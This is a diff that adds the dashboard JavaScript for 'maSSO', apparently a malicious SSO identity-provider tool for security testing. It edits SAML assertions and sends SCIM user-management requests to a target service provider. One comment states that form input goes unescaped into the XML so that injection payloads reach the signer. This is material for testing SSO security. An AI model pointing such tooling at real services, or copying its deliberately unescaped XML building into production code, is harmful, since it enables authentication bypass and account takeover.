+                return head + sep + formattedBody;
+            } catch (e) {
+                return raw;
+            }
+        }
+
+        // Tab support in JSON editor
+        document.getElementById('user-json').addEventListener('keydown', function (e) {
+            if (e.key === 'Tab') {
+                e.preventDefault();
+                const s = this.selectionStart, end = this.selectionEnd;
+                this.value = this.value.substring(0, s) + '  ' + this.value.substring(end);
+                this.selectionStart = this.selectionEnd = s + 2;
+            }
+        });
+
+
+
+        function isSAMLMode() {
+            return Object.keys(currentConfigs).some(p => p.startsWith('/saml') || p === '/metadata');
+        }
+
+        function updateSAMLUI() {
+            const tab = document.getElementById('tab-attacks');
+            const samlTab = document.getElementById('tab-saml');
+            const oidcTab = document.getElementById('tab-oidc-settings');
+            const pill = document.getElementById('mode-pill');
+            if (isSAMLMode()) {
+                if (tab) tab.style.display = '';
+                if (samlTab) samlTab.style.display = '';
+                if (oidcTab) oidcTab.style.display = 'none';
+                document.title = 'maSSO - Malicious Auth Single-Sign-On (SAML)';
+                pill.textContent = 'SAML IdP';
+                pill.style.background = '#a78bfa20';
+                pill.style.color = '#a78bfa';
+            } else {
+                if (samlTab) samlTab.style.display = 'none';
+                if (oidcTab) oidcTab.style.display = '';
+                pill.textContent = 'OIDC IdP';
+            }
+        }
+
+        // ═══════════════════════ SAML ASSERTION CONFIG (NEW) ═══════════════════════
+
+        const samlManagers = {};
+
+        function initSAMLManager(id, initialXml) {
+            samlManagers[id] = { timeout: null };
+            const ta = document.getElementById('resp-' + id);
+            if (ta && initialXml) {
+                ta.value = formatXML(initialXml);
+                autoSizeXML(id);
+            }
+            syncUIToXML(id, true);
+        }
+
+        function syncUIToXML(id, force = false) {
+            if (!samlManagers[id]) return;
+
+            if (samlManagers[id].timeout) clearTimeout(samlManagers[id].timeout);
+
+            const action = () => {
+                const xml = document.getElementById('resp-' + id).value;
+                const doc = new DOMParser().parseFromString(xml, 'text/xml');
+
+                if (doc.getElementsByTagName('parsererror').length > 0) return;
+
+                // Extract NameID
+                const nameIdNode = doc.querySelector('NameID');
+                if (nameIdNode) {
+                    const nameIdEl = document.getElementById('nameid-' + id);
+                    if (nameIdEl) nameIdEl.value = nameIdNode.textContent;
+                    const fmtEl = document.getElementById('nameid-format-' + id);
+                    if (fmtEl) {
+                        const fmt = nameIdNode.getAttribute('Format') || '';
+                        const knownFmts = Array.from(fmtEl.options).map(o => o.value);
+                        fmtEl.value = knownFmts.includes(fmt) ? fmt : '';
+                    }
+                }
+
+                // Extract Conditions
+                const conditionsNode = doc.querySelector('Conditions');
+                if (conditionsNode) {
+                    const nbEl = document.getElementById('notbefore-' + id);
+                    const nooaEl = document.getElementById('notonorafter-' + id);
+                    if (nbEl) nbEl.value = conditionsNode.getAttribute('NotBefore') || '';
+                    if (nooaEl) nooaEl.value = conditionsNode.getAttribute('NotOnOrAfter') || '';
+                    const audienceNode = conditionsNode.querySelector('Audience');
+                    const audEl = document.getElementById('audience-' + id);
+                    if (audEl && audienceNode) audEl.value = audienceNode.textContent;
+                }
+
+                // Extract Attributes
+                const attrContainer = document.getElementById('attrs-' + id);
+                attrContainer.innerHTML = '<h5>Attributes</h5>';
+                const attrs = doc.querySelectorAll('Attribute');
+                attrs.forEach((attr, idx) => {
+                    const name = attr.getAttribute('Name') || '';
+                    const fmt = attr.getAttribute('NameFormat') || 'urn:oasis:names:tc:SAML:2.0:attrname-format:basic';
+                    // Collect all AttributeValue children - multi-valued attrs have several
+                    const valueNodes = attr.querySelectorAll('AttributeValue');
+                    const value = Array.from(valueNodes).map(n => n.textContent).join(', ');
+
+                    const knownFmts = [
+                        'urn:oasis:names:tc:SAML:2.0:attrname-format:basic',
+                        'urn:oasis:names:tc:SAML:2.0:attrname-format:uri',
+                        'urn:oasis:names:tc:SAML:2.0:attrname-format:unspecified'
+                    ];
+                    const isCustom = !knownFmts.includes(fmt);
+
+                    const row = document.createElement('div');
+                    row.className = 'attr-row';
+                    row.innerHTML = `
+                        <input type="text" value="${esc(name)}" placeholder="Name" oninput="updateXMLFromUI('${id}')">
+                        <input type="text" value="${esc(value)}" placeholder="Value (comma-sep for multi)" oninput="updateXMLFromUI('${id}')">
+                        <div>
+                            <select class="attr-format" onchange="toggleAttrCustomFormat(this); updateXMLFromUI('${id}')">
+                                <option value="urn:oasis:names:tc:SAML:2.0:attrname-format:basic" ${!isCustom && fmt.endsWith('basic') ? 'selected' : ''}>basic</option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:attrname-format:uri" ${!isCustom && fmt.endsWith('uri') ? 'selected' : ''}>uri</option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:attrname-format:unspecified" ${!isCustom && fmt.endsWith('unspecified') ? 'selected' : ''}>unspecified</option>
+                                <option value="custom" ${isCustom ? 'selected' : ''}>custom…</option>
+                            </select>
+                            <input type="text" class="attr-format-custom" placeholder="urn:..." value="${isCustom ? esc(fmt) : ''}" style="display:${isCustom ? 'block' : 'none'};" oninput="updateXMLFromUI('${id}')">
+                        </div>
+                        <button class="icon-btn icon-danger" onclick="removeSAMLAttribute('${id}', ${idx})">${SVG_TRASH}</button>
+                    `;
+                    attrContainer.appendChild(row);
+                });
+            };
+
+            if (force) action();
+            else samlManagers[id].timeout = setTimeout(action, 400);
+        }
+
+        function updateXMLFromUI(id) {
+            if (!samlManagers[id]) return;
+
+            // Pure string-level surgery - no DOM parse/serialise round-trip.
+            // Whatever the user typed in a form field is written verbatim into
+            // the raw XML string, so injection payloads reach the signer as-is.
+            let xml = document.getElementById('resp-' + id).value;
+
+            // ── NameID ────────────────────────────────────────────────────────
+            const nameIdVal = (document.getElementById('nameid-' + id) || {}).value || '';
+            const nameIdFmt = (document.getElementById('nameid-format-' + id) || {}).value || '';
+            xml = xml.replace(
+                /<((?:[\w]+:)?NameID)(\s[^>]*)?>[\s\S]*?<\/(?:[\w]+:)?NameID>/,
+                (m, tag, attrs) => {
+                    let a = attrs || '';
+                    if (nameIdFmt) {
+                        a = /Format=/.test(a)
+                            ? a.replace(/Format="[^"]*"/, `Format="${nameIdFmt}"`)
+                            : ` Format="${nameIdFmt}"` + a;
+                    } else {
+                        a = a.replace(/\s*Format="[^"]*"/, '');
+                    }
+                    return `<${tag}${a}>${nameIdVal}</${tag}>`;
+                }
+            );
+
+            // ── Conditions ────────────────────────────────────────────────────
+            const nbVal = (document.getElementById('notbefore-' + id) || {}).value || '';
+            const nooaVal = (document.getElementById('notonorafter-' + id) || {}).value || '';
+            xml = xml.replace(/<((?:[\w]+:)?Conditions)([^>]*)>/, (m, tag, attrs) => {
+                let a = attrs;
+                if (nbVal) {
+                    a = /NotBefore=/.test(a)
+                        ? a.replace(/NotBefore="[^"]*"/, `NotBefore="${nbVal}"`)
+                        : a + ` NotBefore="${nbVal}"`;
+                } else {
+                    a = a.replace(/\s*NotBefore="[^"]*"/, '');
+                }
+                if (nooaVal) {
+                    a = /NotOnOrAfter=/.test(a)
+                        ? a.replace(/NotOnOrAfter="[^"]*"/, `NotOnOrAfter="${nooaVal}"`)
+                        : a + ` NotOnOrAfter="${nooaVal}"`;
+                } else {
+                    a = a.replace(/\s*NotOnOrAfter="[^"]*"/, '');
+                }
+                return `<${tag}${a}>`;
+            });
+
+            // ── Audience ──────────────────────────────────────────────────────
+            const audVal = (document.getElementById('audience-' + id) || {}).value || '';
+            xml = xml.replace(
+                /<((?:[\w]+:)?Audience)>[\s\S]*?<\/((?:[\w]+:)?Audience)>/,
+                (m, open, close) => `<${open}>${audVal}</${close}>`
+            );
+
+            // ── AttributeStatement ────────────────────────────────────────────
+            const attrContainer = document.getElementById('attrs-' + id);
+            const rows = attrContainer ? attrContainer.querySelectorAll('.attr-row') : [];
+
+            // Detect namespace prefix already used in the XML, fall back to 'saml'
+            const nsMatch = xml.match(/<([\w]+):(?:Attribute|AttributeStatement)[\s>]/);
+            const ns = nsMatch ? nsMatch[1] : 'saml';
+
+            const attrLines = Array.from(rows).map(row => {
+                const inputs = row.querySelectorAll('input[type=text]');
+                if (inputs.length < 2) return '';
+                const name = inputs[0].value;
+                const rawVal = inputs[1].value;
+                const sel = row.querySelector('.attr-format');
+                const cust = row.querySelector('.attr-format-custom');
+                let fmt = sel ? sel.value : 'urn:oasis:names:tc:SAML:2.0:attrname-format:basic';
+                if (fmt === 'custom' && cust) fmt = cust.value || fmt;
+                // Split on comma to support multi-valued attributes; trim each token
+                const values = rawVal.split(',').map(v => v.trim()).filter(v => v.length > 0);
+                const valuesXML = (values.length > 0 ? values : ['']).map(
+                    v => `<${ns}:AttributeValue>${v}</${ns}:AttributeValue>`
+                ).join('');
+                return `  <${ns}:Attribute Name="${name}" NameFormat="${fmt}">${valuesXML}</${ns}:Attribute>`;
+            }).filter(Boolean);
+
+            const newStatement = attrLines.length > 0
+                ? `<${ns}:AttributeStatement>\n${attrLines.join('\n')}\n</${ns}:AttributeStatement>`
+                : '';
+
+            if (/<(?:[\w]+:)?AttributeStatement[\s\S]*?<\/(?:[\w]+:)?AttributeStatement>/.test(xml)) {
+                xml = xml.replace(/<(?:[\w]+:)?AttributeStatement[\s\S]*?<\/(?:[\w]+:)?AttributeStatement>/, newStatement);
+            } else if (newStatement) {
+                xml = xml.replace(/(<\/(?:[\w]+:)?Assertion>)/, newStatement + '\n$1');
+            }
+
+            const textarea = document.getElementById('resp-' + id);
+            textarea.value = xml;
+            autoSizeXML(id);
+        }
+
+        function addSAMLAttribute(id) {
+            const container = document.getElementById('attrs-' + id);
+            const row = document.createElement('div');
+            row.className = 'attr-row';
+            row.innerHTML = `
+                <input type="text" value="" placeholder="Name" oninput="updateXMLFromUI('${id}')">
+                <input type="text" value="" placeholder="Value (comma-sep for multi)" oninput="updateXMLFromUI('${id}')">
+                <div>
+                    <select class="attr-format" onchange="toggleAttrCustomFormat(this); updateXMLFromUI('${id}')">
+                        <option value="urn:oasis:names:tc:SAML:2.0:attrname-format:basic" selected>basic</option>
+                        <option value="urn:oasis:names:tc:SAML:2.0:attrname-format:uri">uri</option>
+                        <option value="urn:oasis:names:tc:SAML:2.0:attrname-format:unspecified">unspecified</option>
+                        <option value="custom">custom…</option>
+                    </select>
+                    <input type="text" class="attr-format-custom" placeholder="urn:..." style="display:none;" oninput="updateXMLFromUI('${id}')">
+                </div>
+                <button class="icon-btn icon-danger" onclick="this.parentElement.remove(); updateXMLFromUI('${id}')">${SVG_TRASH}</button>
+            `;
+            container.appendChild(row);
+            updateXMLFromUI(id);
+        }
+
+        function toggleAttrCustomFormat(sel) {
+            const input = sel.parentElement.querySelector('.attr-format-custom');
+            if (input) input.style.display = sel.value === 'custom' ? 'block' : 'none';
+        }
+
+        function removeSAMLAttribute(id, idx) {
+            const container = document.getElementById('attrs-' + id);
+            const rows = container.querySelectorAll('.attr-row');
+            if (rows[idx]) rows[idx].remove();
+            updateXMLFromUI(id);
+        }
+
+        function formatXML(xml) {
+            let formatted = '';
+            let indent = '';
+            const tab = '  ';
+            xml.split(/>\s*</).forEach(function (node) {
+                if (node.match(/^\/\w/)) indent = indent.substring(tab.length);
+                formatted += indent + '<' + node + '>\r\n';
+                if (node.match(/^<?\w[^>]*[^\/]$/)) indent += tab;
+            });
+            return formatted.substring(1, formatted.length - 3);
+        }
+
+        function formatXMLInCard(id) {
+            const ta = document.getElementById('resp-' + id);
+            if (!ta) return;
+            ta.value = formatXML(ta.value);
+            autoSizeXML(id);
+        }
+
+        // ═══════════════════════ SCIM CLIENT UI ═══════════════════════
+
+        let scimConfig = null;
+        let scimUsers = [];
+
+        const SCIM_BODIES = {
+            'POST /Users': JSON.stringify({
+                schemas: ['urn:ietf:params:scim:schemas:core:2.0:User'],
+                userName: 'newuser@example.com',
+                name: { givenName: 'New', familyName: 'User' },
+                emails: [{ value: 'newuser@example.com', primary: true, type: 'work' }],
+                active: true
+            }, null, 2),
+            'PUT /Users/{id}': JSON.stringify({
+                schemas: ['urn:ietf:params:scim:schemas:core:2.0:User'],
+                userName: 'replaced@example.com',
+                name: { givenName: 'Replaced', familyName: 'User' },
+                emails: [{ value: 'replaced@example.com', primary: true, type: 'work' }],
+                active: true
+            }, null, 2),
+            'PATCH /Users/{id}': JSON.stringify({
+                schemas: ['urn:ietf:params:scim:api:messages:2.0:PatchOp'],
+                Operations: [
+                    { op: 'replace', path: 'displayName', value: 'Updated Name' }
+                ]
+            }, null, 2),
+            'POST /Groups': JSON.stringify({
+                schemas: ['urn:ietf:params:scim:schemas:core:2.0:Group'],
+                displayName: 'New Group',
+                members: []
+            }, null, 2),
+            'PATCH /Groups/{id}': JSON.stringify({
+                schemas: ['urn:ietf:params:scim:api:messages:2.0:PatchOp'],
+                Operations: [
+                    { op: 'add', path: 'members', value: [{ value: 'USER_ID_HERE' }] }
+                ]
+            }, null, 2),
+            'POST /Bulk': JSON.stringify({
+                schemas: ['urn:ietf:params:scim:api:messages:2.0:BulkRequest'],
+                Operations: [
+                    {
+                        method: 'POST', path: '/Users', bulkId: 'user-1', data: {
+                            schemas: ['urn:ietf:params:scim:schemas:core:2.0:User'],
+                            userName: 'bulk@example.com', active: true
+                        }
+                    }
+                ]
+            }, null, 2),
+        };
+
+        function buildSCIMRaw(method, path, jsonBody) {
+            const base = (scimConfig && scimConfig.base_url) || 'http://localhost:8080';
+            const fullPath = base.replace(/\/+$/, '') + path;
+            let lines = [method + ' ' + fullPath + ' HTTP/1.1'];
+            lines.push('Host: ' + fullPath.replace(/^https?:\/\//, '').split('/')[0]);
+            lines.push('Content-Type: application/scim+json');
+            lines.push('Accept: application/scim+json, application/json');
+            if (scimConfig && scimConfig.has_token) {
+                lines.push('Authorization: ' + scimConfig.token_type + ' ' + (scimConfig.token || ''));
+            }
+            lines.push('');
+            if (jsonBody) lines.push(jsonBody);
+            return lines.join('\n');
+        }
+
+        function parseSCIMRaw(raw) {
+            const idx = raw.indexOf('\n\n');
+            const headerBlock = idx >= 0 ? raw.substring(0, idx) : raw;
+            const body = idx >= 0 ? raw.substring(idx + 2) : '';
+            const lines = headerBlock.split('\n');
+            const reqLine = lines[0] || '';
+            const parts = reqLine.split(' ');
+            const method = parts[0] || 'GET';
+            const fullUrl = parts[1] || '/';
+            const base = (scimConfig && scimConfig.base_url) || '';
+            let path = fullUrl;
+            if (base && fullUrl.startsWith(base)) {
+                path = fullUrl.substring(base.length) || '/';
+            } else if (fullUrl.startsWith('http')) {
+                try { path = new URL(fullUrl).pathname + new URL(fullUrl).search; } catch (e) { }
+            }
+            const headers = {};
+            for (let i = 1; i < lines.length; i++) {
+                const colon = lines[i].indexOf(':');
+                if (colon > 0) {
+                    const k = lines[i].substring(0, colon).trim();
+                    const v = lines[i].substring(colon + 1).trim();
+                    headers[k] = v;
+                }
+            }
+            const noAuth = !headers['Authorization'];
+            return { method, path, body: body.trim(), headers, no_auth: noAuth };
+        }
+
+
+        async function loadSCIMConfig() {
+            try {
+                const resp = await fetch('/dashboard/api/scim/config');
+                scimConfig = await resp.json();
+                const tab = document.getElementById('tab-scim');
+                if (scimConfig.enabled) {
+                    tab.style.display = '';
+                    document.getElementById('scim-base-url-input').value = scimConfig.base_url;
+                    const tokenDisplay = scimConfig.has_token
+                        ? scimConfig.token_type + ' ' + (scimConfig.token || '')
+                        : 'No token configured';
+                    document.getElementById('scim-auth-info').textContent = tokenDisplay;
+                    scimLoadUsers();
+                    const bodyEl = document.getElementById('scim-body');
+                    bodyEl.addEventListener('input', () => autoSize(bodyEl));
+                    scimEndpointChanged();
+                }
+            } catch (e) { }
+        }
+
+        async function scimSaveBaseURL() {
+            const url = document.getElementById('scim-base-url-input').value.trim();
+            if (!url) return;
+            try {
+                const resp = await fetch('/dashboard/api/scim/config', {
+                    method: 'PUT',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ base_url: url }),
+                });
+                const cfg = await resp.json();
+                scimConfig.base_url = cfg.base_url;
+                document.getElementById('scim-base-url-input').value = cfg.base_url;
+                scimEndpointChanged();
+                showToast('Base URL updated', 'success');
+            } catch (e) { showToast('Failed to update base URL: ' + e.message, 'error'); }
+        }
+
+        async function scimLoadUsers() {
+            try {
+                const resp = await fetch('/dashboard/api/users');
+                scimUsers = await resp.json();
+                const sel = document.getElementById('scim-user-select');
+                sel.innerHTML = '<option value=""> - pick imported user - </option>';
+                scimUsers.forEach(u => {
+                    const opt = document.createElement('option');
+                    opt.value = u.id;
+                    opt.textContent = u.id + ' - ' + (u.username || u.email || '(no name)');
+                    sel.appendChild(opt);
+                });
+            } catch (e) { }
+        }
+
+        function scimUserSelected() {
+            const sel = document.getElementById('scim-user-select');
+            if (sel.value) {
+                document.getElementById('scim-resource-id').value = sel.value;
+            }
+        }
+
+        function scimEndpointChanged() {
+            const sel = document.getElementById('scim-endpoint');
+            const key = sel.value;
+            const [method, ...pathParts] = key.split(' ');
+            let path = pathParts.join(' ');
+            const bodyEl = document.getElementById('scim-body');
+            const idRow = document.getElementById('scim-id-row');
+
+            idRow.style.display = path.includes('{id}') ? '' : 'none';
+
+            const filterRow = document.getElementById('scim-filter-row');
+            if (key === 'GET /Users?filter=') {
+                filterRow.style.display = '';
+                document.getElementById('scim-filter-input').value = 'userName eq "admin"';
+            } else {
+                filterRow.style.display = 'none';
+            }
+
+            const jsonBody = SCIM_BODIES[key] || '';
+            bodyEl.value = buildSCIMRaw(method, path, jsonBody);
+            autoSize(bodyEl);
+        }
+
+        async function scimSendRequest() {
+            const raw = document.getElementById('scim-body').value;
+            const parsed = parseSCIMRaw(raw);
+            let { method, path, body, headers, no_auth } = parsed;
+
+            const resourceId = document.getElementById('scim-resource-id').value.trim();
+            if (resourceId) {
+                path = path.replace(/\{id\}/g, resourceId);
+                if (body) body = body.replace(/\{id\}/g, resourceId);
+            } else if (path.includes('{id}')) {
+                showToast('Enter a Resource ID - the path contains {id}.', 'error');
+                return;
+            }
+
+            const sel = document.getElementById('scim-endpoint');
+            if (sel.value === 'GET /Users?filter=') {
+                const filterVal = document.getElementById('scim-filter-input').value.trim();
+                path = '/Users?filter=' + encodeURIComponent(filterVal || 'userName eq "admin"');
+            }
+
+            const payload = { method, path, headers, no_auth };
+            if (body && method !== 'GET' && method !== 'DELETE') {
+                payload.body = body;
+            }
+
+            const respPanel = document.getElementById('scim-response-panel');
+            const statusEl = document.getElementById('scim-resp-status');
+            const bodyEl = document.getElementById('scim-resp-body');
+            statusEl.textContent = 'Sending...';
+            statusEl.style.color = 'var(--text-dim)';
+            respPanel.style.display = '';
+
+            try {
+                const resp = await fetch('/dashboard/api/scim/send', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload),
+                });
+                const result = await resp.json();
+                const s = result.response.status;
+                statusEl.textContent = `${s} ${result.response.status_text} (${result.response.duration_ms}ms)`;
+                if (s >= 200 && s < 300) statusEl.style.color = 'var(--green)';
+                else if (s >= 400) statusEl.style.color = 'var(--danger)';
+                else statusEl.style.color = 'var(--warning)';
+                try {
+                    bodyEl.textContent = JSON.stringify(JSON.parse(result.response.body), null, 2);
+                } catch (e) {
+                    bodyEl.textContent = result.response.body;
+                }
+            } catch (e) {
+                statusEl.textContent = 'Error: ' + e.message;
+                statusEl.style.color = 'var(--danger)';
+                bodyEl.textContent = '';
+            }
+        }
+
+        async function scimImportUsers() {
+            try {
+                const resp = await fetch('/dashboard/api/scim/import', { method: 'POST' });
+                const result = await resp.json();
+                if (result.error) {
+                    showToast('Import error: ' + result.error + ' (imported ' + result.imported + ')', 'error');
+                } else {
+                    showToast('Imported ' + result.imported + ' users from SP SCIM API', 'success');
+                    loadUsers();
+                    scimLoadUsers();
+                }
+            } catch (e) {
+                showToast('SCIM import failed: ' + e.message, 'error');
+            }
+        }
+
+        // ── Server info / tunnel URL ──
+        let _serverIssuer = '';
+        let _serverIssuerSource = 'default';
+
+        function loadInfo() {
+            fetch('/dashboard/api/info').then(r => r.json()).then(info => {
+                _serverIssuer = info.issuer || '';
+                _serverIssuerSource = info.issuer_source || 'default';
+                const el = document.getElementById('tunnel-url');
+                if (el) el.textContent = _serverIssuer || '(unknown)';
+
+                // Render server info section in both settings panels
+                renderServerInfoSection('server-info-oidc');
+                renderServerInfoSection('server-info-saml');
+            }).catch(() => {
+                const el = document.getElementById('tunnel-url');
+                if (el) el.textContent = '(unavailable)';
+            });
+        }
+
+        function renderServerInfoSection(sectionId) {
+            const sec = document.getElementById(sectionId);
+            if (!sec) return;
+            const isCF = _serverIssuerSource === 'cloudflared';
+            sec.innerHTML = `
+                <h4>Server Info</h4>
+                <div class="saml-settings-grid">
+                    <div class="saml-field full-width">
+                        <label>Public Issuer URL ${isCF ? '<span style="background:#fe983220;color:#fe9832;font-size:10px;padding:2px 6px;border-radius:4px;margin-left:6px;">Cloudflare Tunnel</span>' : ''}</label>
+                        <div style="display:flex;gap:8px;align-items:center;">
+                            <input type="text" value="${esc(_serverIssuer)}" readonly style="flex:1;font-family:monospace;font-size:12px;">
+                            <button class="btn btn-ghost btn-sm" onclick="copyTunnelUrl()">Copy</button>
+                        </div>
+                        ${isCF ? '<span class="hint">This URL is exposed via <code>--cloudflared</code>. Use it as your OIDC issuer / SAML Entity ID in the SP configuration.</span>' : ''}
+                    </div>
+                </div>`;
+        }
+
+        function copyTunnelUrl() {
+            if (!_serverIssuer) return;
+            navigator.clipboard.writeText(_serverIssuer).then(() => {
+                showToast('Issuer URL copied to clipboard', 'success');
+            }).catch(() => {
+                prompt('Copy this URL:', _serverIssuer);
+            });
+        }
+
+        // ── Init ──
+        loadInfo();
+        loadConfig();
+        loadUsers();
+        loadFlowLog();
+        loadSCIMConfig();
+    </script>
+</body>
+
+</html>
